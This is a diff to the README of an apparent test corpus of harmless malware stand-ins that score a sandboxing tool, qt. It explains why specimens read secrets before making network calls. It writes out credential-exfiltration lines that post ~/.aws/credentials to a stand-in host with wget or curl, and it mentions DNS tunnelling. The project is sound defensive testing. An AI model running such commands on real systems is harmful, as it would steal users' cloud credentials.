@@ -4,9 +4,9 @@ A corpus of **harmless stand-ins for malicious code**, and a harness that runs e
 through [quarantine (`qt`)](../README.md) and scores what it caught. It is qt's regression suite
 (the score may never drop) and its public proof (a scoreboard per isolation level).
 
-Status: **Z0, Z1 done; Z2-T1 (8 credential-theft specimens) done**: the specimen format, its
-JSON schema, `zoo validate`, the local sinks (`zoo sinks`), `zoo selfcheck`, `zoo run` (qt +
-scoreboard), and the first real batch in `specimens/`. The remaining specimens
+Status: **Z0, Z1 done; Z2-T1, Z2-T2 done** (14 specimens: 8 credential theft, 6 exfiltration
+channels): the specimen format, its JSON schema, `zoo validate`, the local sinks (`zoo sinks`),
+`zoo selfcheck`, `zoo run` (qt + scoreboard), and the specimens in `specimens/`. The remaining specimens
 follow the plan in
 [docs/BUILD_PLAN.md](docs/BUILD_PLAN.md).
 
@@ -252,8 +252,13 @@ only when every scored run is caught.
 
 Under qt the sinks are unreachable and `*.zoo.test` doesn't resolve, so the network part of a
 specimen always fails: **touch the secret before the network call** (as real stealers do), or
-qt never sees it read. `wget --post-file=~/.aws/credentials http://paste.zoo.test/` fails on DNS
-before opening the file.
+qt never sees it read. `wget --post-file=~/.aws/credentials http://paste.zoo.test/` (and
+`curl -F file=@~/.aws/credentials ...`) fails on DNS before opening the file. Read it first
+(`secret=$(cat ~/.aws/credentials)`), then upload; see `exfil-paste-upload`.
+
+The same limit shapes what qt can prove. Under qt only the DNS lookup itself leaves the
+sandbox, so a secret carried *in* the lookup (`exfil-dns-tunnel`) is seen leaving, while one
+in an HTTP body, header or URL is never sent: qt sees the read and the attempt, not the egress.
 
 ## Develop
 
